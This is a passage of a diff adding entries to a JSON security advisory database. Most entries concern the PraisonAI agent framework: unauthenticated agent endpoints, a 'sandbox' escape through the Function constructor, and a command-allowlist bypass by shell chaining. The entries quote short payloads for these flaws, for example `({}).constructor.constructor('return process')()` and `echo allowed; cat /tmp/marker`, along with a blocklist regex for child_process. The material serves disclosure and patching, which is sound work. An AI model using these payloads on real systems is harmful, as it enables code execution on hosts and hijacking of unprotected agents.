authentication check:\n\n```text\nsrc/praisonai-ts/src/mcp/server.ts\n  403: async startHttp(port: number): Promise",
+      "publishedAt": "2026-06-18T14:26:48Z",
+      "updatedAt": "2026-12-19T00:56:12Z",
+      "url": "https://github.com/advisories/GHSA-j4f3-55x4-r6q2",
+      "references": [
+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-j4f3-55x4-r6q2",
+        "https://github.com/MervinPraison/PraisonAI/commit/709a0387853709a5e2f2c34680fa64cada252c27",
+        "https://github.com/MervinPraison/PraisonAI/releases/tag/v4.6.60",
+        "https://nvd.nist.gov/vuln/detail/cve-2026-57139",
+        "https://github.com/advisories/GHSA-j4f3-55x4-r6q2"
+      ],
+      "patchUrls": [
+        "https://github.com/MervinPraison/PraisonAI/commit/709a0387853709a5e2f2c34680fa64cada252c27"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "praisonai",
+          "ge": "1.5.0",
+          "lt": "1.7.2",
+          "id": "CVE-2026-57139",
+          "ghsaId": "GHSA-j4f3-55x4-r6q2",
+          "cve": "CVE-2026-57139",
+          "cwe": "CWE-306",
+          "sev": "critical",
+          "note": "npm PraisonAI MCPServer exposes unauthenticated HTTP tools/call"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0052
     },
     {
       "id": "CVE-2023-25500",
@@ -32304,6 +33042,44 @@
       "epss": 0.005
     },
     {
+      "id": "CVE-2026-57138",
+      "ghsaId": "GHSA-vmmj-pfw7-fjwp",
+      "cve": "CVE-2026-57138",
+      "cwe": "CWE-184",
+      "sev": "critical",
+      "summary": "npm PraisonAI codeMode sandbox escape via Function constructor",
+      "description": "## Summary\n\nThe published npm package `praisonai` exports a TypeScript built-in tool named `codeMode`. The package describes this tool as executing code in a sandboxed environment, marks its capability as `sandbox: true`, and registers it through the public tools facade.\n\nThe implementation does not create an isolation boundary. It applies a small regular-expression blocklist, sets `process` and `require` to `undefined` inside a plain JavaScript object, and then executes attacker-controlled code with the host process `new Function` constructor:\n\n```text\nconst fn = new Function('sandbox', `with (sandbox) { ${code} }`);\nconst result = fn(sandbox);\n```\n\nBecause this runs in the host V8 context, code inside `codeMode` can use the JavaScript prototype chain to recover the real `Function` constructor:\n\n```text\n({}).constructor.constructor('return process')()\n```\n\nFrom a normal CommonJS application script, the recovered `process` object exposes `process.mainModule.require`. That bypasses the explicit `require('fs')` and `require('child_process')` controls and allows host filesystem access and subprocess execution from code that was supposed to be sandboxed.\n\n## Technical Details\n\nCurrent-head source says `codeMode` is a built-in package tool and explicitly advertises a sandbox boundary:\n\n```text\nsrc/praisonai-ts/src/tools/builtins/code-mode.ts\n  13: description: 'Execute code that can import and use other tools in a sandboxed environment',\n  24: capabilities: {\n  25:   sandbox: true,\n  26:   code: true,\n  28: packageName: 'praisonai',\n  85: description: 'Execute code in a sandboxed environment with access to imported tools. Write files, run code, and get results.',\n```\n\nThe same file implements security as a blocklist of exact source-code patterns:\n\n```text\nsrc/praisonai-ts/src/tools/builtins/code-mode.ts\n  108: const blockedPatterns = [\n  109:   /require\\s*\\(\\s*['\"]child_process['\"]\\s*\\)/,\n  110:   /require\\s*\\(\\s*['\"]fs['\"]\\s*\\)/,\n  111:   /import\\s+.*from\\s+['\"]child_process['\"]/,\n  112:   /process\\.exit/,\n  113:   /eval\\s*\\(/,\n```\n\nIt then tries to hide dangerous globals by shadowing names in a normal object:\n\n```text\nsrc/praisonai-ts/src/tools/builtins/code-mode.ts\n  168: process: undefined,\n  169: require: undefined,\n```\n\nFinally, it executes the untrusted code in the host process using `new Function` and `with (sandbox)`:\n\n```text\nsrc/praisonai-ts/src/tools/builtins/code-mode.ts\n  187: const fn = new Function(\n  188:   'sandbox',\n  189:   `with (sandbox) {",
+      "publishedAt": "2026-06-18T14:26:32Z",
+      "updatedAt": "2026-12-19T00:59:56Z",
+      "url": "https://github.com/advisories/GHSA-vmmj-pfw7-fjwp",
+      "references": [
+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-vmmj-pfw7-fjwp",
+        "https://github.com/MervinPraison/PraisonAI/commit/709a0387853709a5e2f2c34680fa64cada252c27",
+        "https://github.com/MervinPraison/PraisonAI/releases/tag/v4.6.60",
+        "https://nvd.nist.gov/vuln/detail/cve-2026-57138",
+        "https://github.com/advisories/GHSA-vmmj-pfw7-fjwp"
+      ],
+      "patchUrls": [
+        "https://github.com/MervinPraison/PraisonAI/commit/709a0387853709a5e2f2c34680fa64cada252c27"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "praisonai",
+          "ge": "1.4.0",
+          "lt": "1.7.2",
+          "id": "CVE-2026-57138",
+          "ghsaId": "GHSA-vmmj-pfw7-fjwp",
+          "cve": "CVE-2026-57138",
+          "cwe": "CWE-184",
+          "sev": "critical",
+          "note": "npm PraisonAI codeMode sandbox escape via Function constructor"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0049
+    },
+    {
       "id": "CVE-2026-141555",
       "ghsaId": "GHSA-vfhw-gfwp-vxfj",
       "cve": "CVE-2026-141555",
@@ -33429,6 +34205,391 @@
       ],
       "kev": false,
       "epss": 0.0048
+    },
+    {
+      "id": "CVE-2026-15920",
+      "ghsaId": "GHSA-8rmj-xgq5-w9qm",
+      "cve": "CVE-2026-15920",
+      "cwe": "CWE-83",
+      "sev": "medium",
+      "summary": "Django admin allows stored cross-site scripting through URLField links",
+      "description": "An issue was discovered in Django 5.2 before 5.2.17 and 6.0 before 6.0.8. `django.contrib.admin.utils.display_for_field()` renders `URLField` values as clickable links in the admin without validating the URL. A value stored with an unsafe scheme is displayed as a link on changelist and read-only admin pages, which allows cross-site scripting against staff users who click the link. Exploitation requires the unsafe value to already be stored in the database. `URLField` validation through a `ModelForm` or the admin rejects unsafe schemes, so this affects applications that persist `URLField` data without running model validation, for example through direct queryset writes, deserialization, or bulk import of untrusted input. Django would like to thank Egor Saltykov for reporting this issue.",
+      "publishedAt": "2026-08-04T18:31:27Z",
+      "updatedAt": "2026-12-18T23:16:07Z",
+      "url": "https://github.com/advisories/GHSA-8rmj-xgq5-w9qm",
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-15920",
+        "https://github.com/django/django/commit/13debb622a32720bda1bccda7622fd14fbf3931b",
+        "https://github.com/django/django/commit/47511a21026cdd721d8fbf8571cc079bc38bb46d",
+        "https://github.com/django/django/commit/5a260d309a4c8010c2ebda24eb758a5d95e2508a",
+        "https://github.com/django/django/commit/b9adb81339cc418f8f56b1050cca6dfec3ab6349",
+        "https://docs.djangoproject.com/en/dev/releases/security",
+        "https://www.djangoproject.com/weblog/2026/aug/04/security-releases",
+        "https://docs.djangoproject.com/en/dev/releases/5.2.17",
+        "https://docs.djangoproject.com/en/dev/releases/6.0.8",
+        "https://docs.djangoproject.com/en/dev/releases/6.1",
+        "https://github.com/advisories/GHSA-8rmj-xgq5-w9qm"
+      ],
+      "patchUrls": [
+        "https://github.com/django/django/commit/13debb622a32720bda1bccda7622fd14fbf3931b",
+        "https://github.com/django/django/commit/47511a21026cdd721d8fbf8571cc079bc38bb46d",
+        "https://github.com/django/django/commit/5a260d309a4c8010c2ebda24eb758a5d95e2508a",
+        "https://github.com/django/django/commit/b9adb81339cc418f8f56b1050cca6dfec3ab6349"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "Django",
+          "ge": "5.2",
+          "lt": "5.2.17",
+          "id": "CVE-2026-15920",
+          "ghsaId": "GHSA-8rmj-xgq5-w9qm",
+          "cve": "CVE-2026-15920",
+          "cwe": "CWE-83",
+          "sev": "medium",
+          "note": "Django admin allows stored cross-site scripting through URLField links"
+        },
+        {
+          "ecosystem": "pip",
+          "name": "Django",
+          "ge": "6.0",
+          "lt": "6.0.8",
+          "id": "CVE-2026-15920",
+          "ghsaId": "GHSA-8rmj-xgq5-w9qm",
+          "cve": "CVE-2026-15920",
+          "cwe": "CWE-83",
+          "sev": "medium",
+          "note": "Django admin allows stored cross-site scripting through URLField links"
+        },
+        {
+          "ecosystem": "pip",
+          "name": "Django",
+          "ge": "6.1a1",
+          "lt": "6.1",
+          "id": "CVE-2026-15920",
+          "ghsaId": "GHSA-8rmj-xgq5-w9qm",
+          "cve": "CVE-2026-15920",
+          "cwe": "CWE-83",
+          "sev": "medium",
+          "note": "Django admin allows stored cross-site scripting through URLField links"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0047
+    },
+    {
+      "id": "CVE-2026-91860",
+      "ghsaId": "GHSA-gwfx-7pfc-xg68",
+      "cve": "CVE-2026-91860",
+      "cwe": "CWE-1321",
+      "sev": "medium",
+      "summary": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers",
+      "description": "A prototype pollution vulnerability exists in the deep merge helpers of Vaadin Charts and Vaadin Component Base. Merging an object the application does not control into a chart configuration or into a component's i18n property writes onto Object.prototype, making the injected properties visible to every object in the running application.\n\nSee https://vaadin.com/security/cve-2026-91860 for the full advisory, the affected version table and the fixed releases.",
+      "publishedAt": "2026-12-18T21:45:35Z",
+      "updatedAt": "2026-12-18T21:45:42Z",
+      "url": "https://github.com/advisories/GHSA-gwfx-7pfc-xg68",
+      "references": [
+        "https://github.com/vaadin/web-components/security/advisories/GHSA-gwfx-7pfc-xg68",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-91860",
+        "https://github.com/vaadin/web-components/pull/12559",
+        "https://github.com/vaadin/web-components/pull/12496",
+        "https://github.com/vaadin/web-components/pull/12494",
+        "https://github.com/vaadin/web-components/pull/12493",
+        "https://github.com/vaadin/web-components/pull/12492",
+        "https://github.com/vaadin/web-components/pull/12483",
+        "https://github.com/vaadin/web-components/commit/e00c79239da164a7806916eac9d7461a3e48be66",
+        "https://github.com/vaadin/web-components/commit/dbe2aa0454ff0b4ef0de3ba6f6365d91d3727620",
+        "https://github.com/vaadin/web-components/commit/d9131b369b101bb8bee770045510771f16bb19a5",
+        "https://github.com/vaadin/web-components/commit/cbfd7ac32f4c9b04a990a09d069fade6efb451cc"
+      ],
+      "patchUrls": [
+        "https://github.com/vaadin/web-components/pull/12559",
+        "https://github.com/vaadin/web-components/pull/12496",
+        "https://github.com/vaadin/web-components/pull/12494",
+        "https://github.com/vaadin/web-components/pull/12493",
+        "https://github.com/vaadin/web-components/pull/12492",
+        "https://github.com/vaadin/web-components/pull/12483"
+      ],
+      "packages": [
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "23.0.0",
+          "lt": "23.6.14",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.0.0",
+          "lt": "24.9.21",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.10.0",
+          "lt": "24.10.10",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "25.0.0",
+          "lt": "25.1.12",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "25.2.0",
+          "lt": "25.2.7",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.7.0",
+          "lt": "24.9.21",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.10.0",
+          "lt": "24.10.10",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "25.0.0",
+          "lt": "25.1.12",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "25.2.0",
+          "lt": "25.2.7",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-charts-flow",
+          "ge": "23.0.0",
+          "lt": "23.6.14",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-charts-flow",
+          "ge": "24.0.0",
+          "lt": "24.9.21",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-charts-flow",
+          "ge": "24.10.0",
+          "lt": "24.10.10",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-charts-flow",
+          "ge": "25.0.0",
+          "lt": "25.1.12",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-charts-flow",
+          "ge": "25.2.0",
+          "lt": "25.2.7",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/charts",
+          "ge": "23.0.0",
+          "lt": "23.6.5",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/charts",
+          "ge": "24.0.0",
+          "lt": "24.9.18",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/charts",
+          "ge": "24.10.0",
+          "lt": "24.10.5",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/charts",
+          "ge": "25.0.0",
+          "lt": "25.1.12",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/charts",
+          "ge": "25.2.0",
+          "lt": "25.2.9",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/component-base",
+          "ge": "24.7.0",
+          "lt": "24.9.18",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/component-base",
+          "ge": "24.10.0",
+          "lt": "24.10.5",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/component-base",
+          "ge": "25.0.0",
+          "lt": "25.1.12",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@vaadin/component-base",
+          "ge": "25.2.0",
+          "lt": "25.2.9",
+          "id": "CVE-2026-91860",
+          "ghsaId": "GHSA-gwfx-7pfc-xg68",
+          "cve": "CVE-2026-91860",
+          "cwe": "CWE-1321",
+          "sev": "medium",
+          "note": "Prototype pollution in Vaadin Charts and Component Base deep merge helpers"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0047
     },
     {
       "id": "CVE-2026-102355",
@@ -38378,6 +39539,45 @@
       "epss": 0.0042
     },
     {
+      "id": "CVE-2026-57118",
+      "ghsaId": "GHSA-x8cv-xmq7-p8xp",
+      "cve": "CVE-2026-57118",
+      "cwe": "CWE-306",
+      "sev": "critical",
+      "summary": "PraisonAI AgentTeam.launch exposes unauthenticated remote agent listing and invocation endpoints",
+      "description": "# PraisonAI `AgentTeam.launch()` exposes unauthenticated remote agent invocation endpoints\n\n## Summary\n\nPraisonAI's documented Python `AgentTeam.launch()` / `Agents.launch()` HTTP server starts externally reachable agent invocation endpoints without any authentication enforcement.\n\nThe current implementation registers `GET /{path}/list`, `POST /{path}`, and `POST /{path}/{agent_id}` routes. The POST routes directly call `agent.chat(...)`. Requests with no `Authorization` header are accepted, and requests with an obviously wrong bearer token are also accepted. The default Python API bind host for `Agents.launch()` is `0.0.0.0`, and official documentation shows `host=\"0.0.0.0\"` for remote access.\n\nThis is a sibling/incomplete-fix variant of PraisonAI's prior unauthenticated API server and call server advisory family. Nearby server surfaces were hardened to require tokens, fail closed, or bind locally by default, but the `AgentTeam.launch()` FastAPI path still exposes unauthenticated agent execution on current upstream main and the latest release.\n\nThis report is scoped to the Python `AgentTeam.launch()` / `Agents.launch()` route-registration path. It does not require adjudicating whether the separate `praisonai serve agents --api-key` CLI path is correctly enforced.\n\n## Affected Components\n\n- Package: `praisonaiagents`\n- Current upstream main tested: `2f9677abb2ea68eab864ee8b6a828fd0141612e1`\n- Latest release tag tested: `v4.6.57`\n- Primary file: `src/praisonai-agents/praisonaiagents/agents/agents.py`\n- Current line references: `AgentTeam.launch()` begins at line 1923;\n  the group `POST` route is registered at line 2007; the group handler invokes\n  `agent_instance.chat(...)` at line 2042; the unauthenticated list route is\n  registered at line 2086; per-agent handlers invoke `agent.chat(...)` at line\n  2117.\n- Primary class/API: `AgentTeam.launch()` / exported alias `Agents`\n- Affected routes:\n  - `GET /{path}/list`: lists deployed agents.\n  - `POST /{path}`: sequentially invokes all agents in the team.\n  - `POST /{path}/{agent_id}`: invokes a specific agent.\n\nCurrent vulnerable sink:\n\n```python\n@app.post(path)\nasync def handle_query(request: Request, query_data: Optional[AgentQuery] = None):\n    ...\n    response = await loop.run_in_executor(\n        None,\n        copy_context_to_callable(lambda ci=current_input: agent_instance.chat(ci)),\n    )\n```\n\nPer-agent sink:\n\n```python\napp.post(agent_path)(create_agent_handler(agent_instance))\n...\nresponse = await loop",
+      "publishedAt": "2026-06-18T13:57:32Z",
+      "updatedAt": "2026-12-19T01:09:41Z",
+      "url": "https://github.com/advisories/GHSA-x8cv-xmq7-p8xp",
+      "references": [
+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-x8cv-xmq7-p8xp",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-57118",
+        "https://github.com/MervinPraison/PraisonAI/commit/b4270173d4123fb1ee8910588f0896668ee21b59",
+        "https://github.com/MervinPraison/PraisonAI/releases/tag/v4.6.59",
+        "https://github.com/pypa/advisory-database/tree/main/vulns/praisonaiagents/PYSEC-2026-3537.yaml",
+        "https://pypi.org/project/praisonaiagents",
+        "https://github.com/advisories/GHSA-x8cv-xmq7-p8xp"
+      ],
+      "patchUrls": [
+        "https://github.com/MervinPraison/PraisonAI/commit/b4270173d4123fb1ee8910588f0896668ee21b59"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "praisonaiagents",
+          "lt": "1.6.59",
+          "id": "CVE-2026-57118",
+          "ghsaId": "GHSA-x8cv-xmq7-p8xp",
+          "cve": "CVE-2026-57118",
+          "cwe": "CWE-306",
+          "sev": "critical",
+          "note": "PraisonAI AgentTeam.launch exposes unauthenticated remote agent listing and invocation endpoints"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0041
+    },
+    {
       "id": "CVE-2026-114582",
       "ghsaId": "GHSA-c37w-4pqp-2hm7",
       "cve": "CVE-2026-114582",
@@ -40255,6 +41455,44 @@
       "epss": 0.004
     },
     {
+      "id": "CVE-2026-57136",
+      "ghsaId": "GHSA-vjv9-7m7j-h833",
+      "cve": "CVE-2026-57136",
+      "cwe": "CWE-78",
+      "sev": "high",
+      "summary": "npm PraisonAI SandboxExecutor allowedCommands bypass via shell chaining",
+      "description": "## Summary\n\nThe published npm package `praisonai` exports `SandboxExecutor`, `CommandValidator`, and `sandboxExec` as \"safe command execution with restrictions.\" When `allowedCommands` is configured, `CommandValidator` checks only the first whitespace-delimited token of the command string. `SandboxExecutor` then passes the entire original string to `spawn(\"sh\", [\"-c\", command])`.\n\nWith a policy that allows only `echo`, this direct command is correctly rejected:\n\n```sh\ncat /tmp/marker\n```\n\nbut this chained command is accepted and executed:\n\n```sh\necho allowed; cat /tmp/marker\n```\n\nThe shell executes `cat` even though `cat` is not allowlisted. This bypasses the command allowlist and can execute arbitrary shell commands with the PraisonAI process privileges when an application, CLI workflow, or agent pipeline exposes sandbox command execution to lower-trust users, prompts, or model output.\n\nThe PoV is deterministic and local-only. It creates and reads only a temporary marker file.\n\n## Technical Details\n\nIn `src/praisonai-ts/src/cli/features/sandbox-executor.ts`, `CommandValidator.validate()` normalizes the command and authorizes only the first whitespace token:\n\n```ts\nconst normalized = command.toLowerCase().trim();\n\nif (this.allowedCommands) {\n  const baseCmd = normalized.split(/\\s+/)[0];\n  if (!this.allowedCommands.includes(baseCmd)) {\n    return { valid: false, reason: `Command '${baseCmd}' not in allowlist` };\n  }\n}\n```\n\nThe denylist does not generally reject shell separators. It blocks a few specific patterns such as `; rm`, but not `; cat`, `&&`, `||`, backticks, `$()`, or newline as a general policy boundary.\n\n`SandboxExecutor.spawn()` then executes the unmodified command string through a shell:\n\n```ts\nconst proc = spawn('sh', ['-c', command], {\n  cwd: this.config.cwd,\n  env,\n  timeout: this.config.timeout,\n  stdio: ['pipe', 'pipe', 'pipe']\n});\n```\n\nThat creates a mismatch: the allowlist authorizes one command token, but the shell interprets the whole string as a script.\n\nThe published `npm:praisonai@1.7.1` dist files preserve the same behavior:\n\n- `dist/cli/features/sandbox-executor.js` checks only `baseCmd`.\n- `dist/cli/features/sandbox-executor.js` later invokes `spawn(\"sh\", [\"-c\", command])`.\n- `dist/index.js` exports `SandboxExecutor`, `CommandValidator`, and `sandboxExec`.\n\n### Why This Is Not Intended Behavior\n\nPraisonAI's sandbox docs describe sandbox execution as a security feature for AI-generated commands, with command validation, resource l",
+      "publishedAt": "2026-06-18T14:26:34Z",
+      "updatedAt": "2026-12-19T00:59:17Z",
+      "url": "https://github.com/advisories/GHSA-vjv9-7m7j-h833",
+      "references": [
+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-vjv9-7m7j-h833",
+        "https://github.com/MervinPraison/PraisonAI/commit/709a0387853709a5e2f2c34680fa64cada252c27",
+        "https://github.com/MervinPraison/PraisonAI/releases/tag/v4.6.60",
+        "https://nvd.nist.gov/vuln/detail/cve-2026-57136",
+        "https://github.com/advisories/GHSA-vjv9-7m7j-h833"
+      ],
+      "patchUrls": [
+        "https://github.com/MervinPraison/PraisonAI/commit/709a0387853709a5e2f2c34680fa64cada252c27"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "praisonai",
+          "ge": "1.2.3",
+          "lt": "1.7.2",
+          "id": "CVE-2026-57136",
+          "ghsaId": "GHSA-vjv9-7m7j-h833",
+          "cve": "CVE-2026-57136",
+          "cwe": "CWE-78",
+          "sev": "high",
+          "note": "npm PraisonAI SandboxExecutor allowedCommands bypass via shell chaining"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0039
+    },
+    {
       "id": "CVE-2026-85273",
       "ghsaId": "GHSA-h8xp-g5cq-35xw",
       "cve": "CVE-2026-85273",
@@ -41379,6 +42617,44 @@
       ],
       "kev": false,
       "epss": 0.0038
+    },
+    {
+      "id": "CVE-2026-57140",
+      "ghsaId": "GHSA-9752-mhqh-h34f",
+      "cve": "CVE-2026-57140",
+      "cwe": "CWE-306",
+      "sev": "critical",
+      "summary": "npm PraisonAI AgentOS exposes unauthenticated agent listing and invocation",
+      "description": "## Summary\n\nThe published npm package `praisonai` ships a TypeScript `AgentOS` HTTP server that defaults to `host: \"0.0.0.0\"` and registers sensitive agent routes without any authentication or authorization middleware.\n\nWhen a developer starts `AgentOS`, a network attacker who can reach the service can:\n\n- read configured agent names, roles, and the first 100 characters of each agent's instructions through `GET /api/agents`; and\n- invoke the selected agent through `POST /api/chat` without credentials.\n\nThis is distinct from the existing Python/PyPI AgentOS and API-server advisories. The affected package here is `npm:praisonai`; the current published npm package is `1.7.1`, and the same TypeScript source is still present in refreshed `origin/main` at `v4.6.58`.\n\n## Technical Details\n\n`AgentOSConfig` exposes host, CORS, and API-prefix settings but no authentication token, auth mode, or authorization callback.\n\nRelevant current-head source:\n\n```text\nsrc/praisonai-ts/src/os/config.ts\n  26: host?: string;              // default: \"0.0.0.0\"\n  35: corsOrigins?: string[];     // default: [\"*\"]\n  66: export const DEFAULT_AGENTOS_CONFIG = {\n  68:     host: '0.0.0.0',\n  71:     corsOrigins: ['*'],\n```\n\n`AgentOS._createApp()` registers JSON parsing and CORS handling, then immediately registers routes. There is no middleware between body parsing and route registration that validates an API key, bearer token, session, origin-bound secret, or any other credential.\n\nRelevant current-head source:\n\n```text\nsrc/praisonai-ts/src/os/agentos.ts\n  179: app.use(express.json());\n  182: // Add CORS middleware\n  204: // Register routes\n  205: this._registerRoutes(app);\n```\n\nThe sensitive routes are then exposed:\n\n```text\nsrc/praisonai-ts/src/os/agentos.ts\n  235: app.get(`${apiPrefix}/agents`, ...)\n  240: instructions: agent.instructions ? ... : null\n  250: app.post(`${apiPrefix}/chat`, ...)\n  273: const response = await agent.chat(message);\n  331: const host = options.host || this.config.host;\n  338: this._server = app.listen(port, host, ...)\n```\n\nBecause the default host is `0.0.0.0`, `await app.serve({ port: 8000 })` listens on all interfaces unless the developer explicitly overrides `host`.\n\n### Why This Is Not Intended Behavior\n\nPraisonAI's official TypeScript documentation describes the npm package as a production-ready multi-agent framework and directs users to install it with `npm install praisonai`.\n\nPraisonAI's security documentation says security reports should include aff",
+      "publishedAt": "2026-06-18T14:26:42Z",
+      "updatedAt": "2026-12-19T00:56:51Z",
+      "url": "https://github.com/advisories/GHSA-9752-mhqh-h34f",
+      "references": [
